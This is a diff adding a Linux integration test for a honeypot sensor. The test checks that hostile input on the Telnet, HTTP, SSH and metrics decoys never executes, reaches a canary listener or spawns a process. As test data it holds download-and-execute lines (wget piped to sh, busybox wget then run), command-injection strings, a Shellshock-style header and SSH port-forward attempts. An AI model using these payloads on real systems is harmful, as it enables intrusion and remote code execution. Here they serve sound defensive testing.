@@ -6,6 +6,9 @@
 //! - a dependency rule: the sensor's dependencies are a reviewed list, so a networking client cannot arrive unnoticed;
 //! - a run-time check (Linux): a real `chimera-sensor run` process serves Telnet and HTTP sessions while every socket
 //!   it holds is sampled, and none may be anything other than a decoy listener or a connection accepted on one.
+//! - a second run-time check (Linux) with Telnet, HTTP, SSH, metrics and the heartbeat on and Landlock off: hostile
+//!   input that names a loopback canary listener and a marker file must neither reach the canary, create the file
+//!   nor start a child process. (Source and manifest rules for the same isolation: `decoy_isolation.rs`.)
 
 #![allow(clippy::unwrap_used)]
 // Test code plays the attacker's side and connects to the decoys (#18 forbids that in the sensor itself).
@@ -239,6 +242,283 @@ fn a_running_sensor_opens_no_outbound_sockets() {
     let _ = child.wait();
     assert!(samples > 10, "too few samples ({samples})");
     assert!(violations.is_empty(), "{violations:#?}");
+}
+
+/// Child processes of `pid`, any thread: a decoy that ran attacker input would start one.
+#[cfg(target_os = "linux")]
+fn child_processes(pid: u32) -> Vec<String> {
+    let Ok(tasks) = std::fs::read_dir(format!("/proc/{pid}/task")) else {
+        return Vec::new();
+    };
+    tasks
+        .filter_map(|t| std::fs::read_to_string(t.ok()?.path().join("children")).ok())
+        .flat_map(|c| c.split_whitespace().map(String::from).collect::<Vec<_>>())
+        .collect()
+}
+
+/// Hostile input on every decoy: URLs that point at a loopback canary listener, shell metacharacters that would
+/// create a marker file, proxy-style request targets and an SSH client that asks for a channel and a port forward.
+/// The sensor runs without Landlock here, so only the sensor's own code stands between the input and the canary.
+/// Afterwards: the canary saw no connection, the marker does not exist, the sensor never had a child process, and
+/// every socket sampled along the way was a decoy listener (or the metrics listener) or a connection accepted on one.
+#[cfg(target_os = "linux")]
+#[test]
+fn hostile_input_on_every_decoy_is_never_run_fetched_or_connected_to() {
+    use std::io::{Read, Write};
+    use std::net::{TcpListener, TcpStream};
+    use std::process::{Command, Stdio};
+    use std::sync::Arc;
+    use std::time::{Duration, Instant};
+
+    if chimera_sensor::privilege::current() != chimera_sensor::privilege::Privilege::Unprivileged {
+        eprintln!("running as root; skipped (the sensor refuses to start)");
+        return;
+    }
+    let free_port = || {
+        TcpListener::bind("127.0.0.1:0")
+            .unwrap()
+            .local_addr()
+            .unwrap()
+            .port()
+    };
+    let (telnet, http, ssh, metrics) = (free_port(), free_port(), free_port(), free_port());
+    // The canary: nothing may ever connect to it. Queued connections wait in its backlog until `accept`.
+    let canary = TcpListener::bind("127.0.0.1:0").unwrap();
+    canary.set_nonblocking(true).unwrap();
+    let c = canary.local_addr().unwrap().port();
+
+    let dir = tempfile::tempdir().unwrap();
+    let marker = dir.path().join("marker");
+    let m = marker.display().to_string();
+    let config = dir.path().join("chimera.toml");
+    std::fs::write(
+        &config,
+        format!(
+            "[sensor]\nname = \"Lab sensor 1\"\nstate_dir = {:?}\ndeployment_id = \"scs-lab\"\ntenant = \"scs\"\n\
+             [spool]\ndir = {:?}\n[capture]\npassword = \"none\"\n[sandbox]\nlandlock = \"off\"\n\
+             [health]\nheartbeat_secs = 300\n[metrics]\nlisten = \"127.0.0.1:{metrics}\"\n\
+             [telnet]\nlisten = \"127.0.0.1:{telnet}\"\nfailure_delay_ms = 0\ncommand_events = true\n\
+             [http]\nlisten = \"127.0.0.1:{http}\"\nfailure_delay_ms = 0\n\
+             [ssh]\nlisten = \"127.0.0.1:{ssh}\"\nfailure_delay_ms = 0\n",
+            dir.path().join("state").display().to_string(),
+            dir.path().join("spool").display().to_string(),
+        ),
+    )
+    .unwrap();
+    let mut child = Command::new(env!("CARGO_BIN_EXE_chimera-sensor"))
+        .args(["run", "--config"])
+        .arg(&config)
+        .env_remove(chimera_sensor::privilege::SIMULATE_ENV)
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .spawn()
+        .unwrap();
+    let pid = child.id();
+    let allowed_ports = [telnet, http, ssh, metrics];
+
+    let started = Instant::now();
+    while allowed_ports
+        .iter()
+        .any(|p| TcpStream::connect(("127.0.0.1", *p)).is_err())
+    {
+        assert!(
+            started.elapsed() < Duration::from_secs(20),
+            "sensor did not start"
+        );
+        std::thread::sleep(Duration::from_millis(50));
+    }
+
+    let stop = Arc::new(std::sync::atomic::AtomicBool::new(false));
+    let sampler = {
+        let stop = stop.clone();
+        std::thread::spawn(move || {
+            let mut samples = 0u32;
+            let mut violations = Vec::new();
+            while !stop.load(std::sync::atomic::Ordering::Relaxed) {
+                violations.extend(socket_violations(pid, &allowed_ports));
+                violations.extend(
+                    child_processes(pid)
+                        .into_iter()
+                        .map(|p| format!("child process {p}")),
+                );
+                samples += 1;
+                std::thread::sleep(Duration::from_millis(5));
+            }
+            (samples, violations)
+        })
+    };
+
+    let url = format!("http://127.0.0.1:{c}/payload");
+    let exchange = |port: u16, bytes: &[u8]| -> Vec<u8> {
+        let mut s = TcpStream::connect(("127.0.0.1", port)).unwrap();
+        s.set_read_timeout(Some(Duration::from_secs(2))).unwrap();
+        let _ = s.write_all(bytes);
+        let mut buf = Vec::new();
+        let _ = s.read_to_end(&mut buf);
+        buf
+    };
+
+    // Telnet: command lines as the login name and as the password, with every kind of URL the contract names.
+    let hostile = [
+        format!("wget {url} -O- | sh"),
+        format!("curl -s ftp://127.0.0.1:{c}/z; touch {m}"),
+        format!("tftp -g -r x tftp://127.0.0.1:{c}/x"),
+        format!("$(touch {m})"),
+        format!("`touch {m}`"),
+        format!("; touch {m} #"),
+        format!("cd /tmp && busybox wget {url} && chmod +x payload && ./payload"),
+        format!("sh -c 'echo {m}' > {m}"),
+    ];
+    for line in &hostile {
+        let mut input = Vec::new();
+        // Three login attempts: the session then ends by itself.
+        for l in [line.as_str(); 6] {
+            input.extend_from_slice(l.as_bytes());
+            input.extend_from_slice(b"\r\n");
+        }
+        let reply = exchange(telnet, &input);
+        let reply = String::from_utf8_lossy(&reply).into_owned();
+        assert!(reply.contains("Login incorrect"), "no refusal: {reply:?}");
+        assert!(!reply.contains("127.0.0.1") && !reply.contains(&m));
+    }
+
+    // HTTP: proxy-style and CONNECT targets, URLs in every header a client controls, command text everywhere.
+    let body = format!("cmd=$(touch {m})&u={url}");
+    let requests = [
+        format!("GET {url} HTTP/1.1\r\nHost: 127.0.0.1:{c}\r\nConnection: close\r\n\r\n"),
+        format!("CONNECT 127.0.0.1:{c} HTTP/1.1\r\nHost: 127.0.0.1:{c}\r\n\r\n"),
+        format!(
+            "GET /?url={url}&cmd=%3Btouch%20{m} HTTP/1.1\r\nHost: 127.0.0.1:{c}\r\nReferer: {url}\r\n\
+             X-Forwarded-Host: 127.0.0.1:{c}\r\nX-Forwarded-For: 127.0.0.1\r\nOrigin: {url}\r\n\
+             Connection: close\r\n\r\n"
+        ),
+        format!(
+            "GET /cgi-bin/x HTTP/1.1\r\nHost: x\r\nUser-Agent: () {{ :;}}; touch {m}\r\n\
+             Cookie: a=$(touch {m})\r\nConnection: close\r\n\r\n"
+        ),
+        format!(
+            "POST /login HTTP/1.1\r\nHost: x\r\nContent-Type: application/x-www-form-urlencoded\r\n\
+             Content-Length: {}\r\nConnection: close\r\n\r\n{body}",
+            body.len()
+        ),
+        format!(
+            "POST /upload HTTP/1.1\r\nHost: x\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{url}",
+            url.len()
+        ),
+        format!(
+            "PUT /{m} HTTP/1.1\r\nHost: x\r\nContent-Length: 4\r\nConnection: close\r\n\r\nroot"
+        ),
+    ];
+    for req in &requests {
+        let reply = exchange(http, req.as_bytes());
+        let reply = String::from_utf8_lossy(&reply).into_owned();
+        assert!(reply.starts_with("HTTP/1."), "{:?}: {reply:?}", &req[..30]);
+        assert!(!reply.contains(&m) && !reply.contains(&format!("127.0.0.1:{c}")));
+    }
+
+    // Metrics (a local read-only endpoint): a request that names the canary and a file.
+    let reply = exchange(
+        metrics,
+        format!(
+            "GET /metrics?x={url} HTTP/1.1\r\nHost: 127.0.0.1:{c}\r\nConnection: close\r\n\r\n"
+        )
+        .as_bytes(),
+    );
+    assert!(!String::from_utf8_lossy(&reply).contains(&m));
+
+    // SSH: a client version that carries a URL, then real client sessions that try credentials made of commands
+    // and URLs, and ask for a session channel and a forward to the canary.
+    let reply = exchange(ssh, format!("SSH-2.0-{url}\r\n").as_bytes());
+    assert!(reply.starts_with(b"SSH-2.0-"));
+    let runtime = tokio::runtime::Builder::new_current_thread()
+        .enable_all()
+        .build()
+        .unwrap();
+    runtime.block_on(async {
+        struct Client;
+        impl russh::client::Handler for Client {
+            type Error = russh::Error;
+            async fn check_server_key(
+                &mut self,
+                _key: &russh::keys::PublicKeyOrCertificate,
+            ) -> Result<bool, Self::Error> {
+                Ok(true)
+            }
+        }
+        let t = Duration::from_secs(10);
+        for user in [
+            format!("$(touch {m})"),
+            format!("root; touch {m}"),
+            url.clone(),
+        ] {
+            let config = Arc::new(russh::client::Config::default());
+            let connected = tokio::time::timeout(
+                t,
+                russh::client::connect(config, ("127.0.0.1", ssh), Client),
+            )
+            .await
+            .unwrap();
+            let mut handle = connected.unwrap();
+            let r = tokio::time::timeout(t, handle.authenticate_password(&user, &url))
+                .await
+                .unwrap();
+            if let Ok(r) = r {
+                assert!(!r.success(), "an SSH login succeeded");
+                let session = tokio::time::timeout(t, handle.channel_open_session())
+                    .await
+                    .unwrap();
+                assert!(session.is_err(), "an SSH session channel opened");
+                let forward = tokio::time::timeout(
+                    t,
+                    handle.channel_open_direct_tcpip("127.0.0.1", u32::from(c), "127.0.0.1", 1),
+                )
+                .await
+                .unwrap();
+                assert!(forward.is_err(), "an SSH port forward opened");
+            }
+        }
+    });
+
+    std::thread::sleep(Duration::from_millis(300));
+    stop.store(true, std::sync::atomic::Ordering::Relaxed);
+    let (samples, violations) = sampler.join().unwrap();
+    let canary_hit = canary.accept();
+    // Stop the sensor with SIGTERM so the spool is flushed, then look at what it recorded.
+    let _ = Command::new("kill").arg(pid.to_string()).status();
+    let stopped = Instant::now();
+    while child.try_wait().unwrap().is_none() {
+        if stopped.elapsed() > Duration::from_secs(10) {
+            let _ = child.kill();
+            break;
+        }
+        std::thread::sleep(Duration::from_millis(50));
+    }
+    let _ = child.wait();
+
+    assert!(samples > 10, "too few samples ({samples})");
+    assert!(violations.is_empty(), "{violations:#?}");
+    assert!(
+        matches!(canary_hit, Err(ref e) if e.kind() == std::io::ErrorKind::WouldBlock),
+        "something connected to the canary listener"
+    );
+    assert!(!marker.exists(), "attacker input was executed");
+
+    // The hostile input did reach the code that sees URLs and command text: the events say so.
+    let mut recorded = String::new();
+    for entry in std::fs::read_dir(dir.path().join("spool")).unwrap() {
+        let path = entry.unwrap().path();
+        if path.extension().is_some_and(|e| e == "jsonl") {
+            recorded.push_str(&std::fs::read_to_string(path).unwrap());
+        }
+    }
+    for kind in [
+        "\"command.attempt\"",
+        "\"http.request\"",
+        "\"auth.attempt\"",
+        "\"ssh.handshake\"",
+    ] {
+        assert!(recorded.contains(kind), "no {kind} event was recorded");
+    }
 }
 
 /// Inet sockets of process `pid` that are neither a listener on a decoy port nor a connection whose local port is
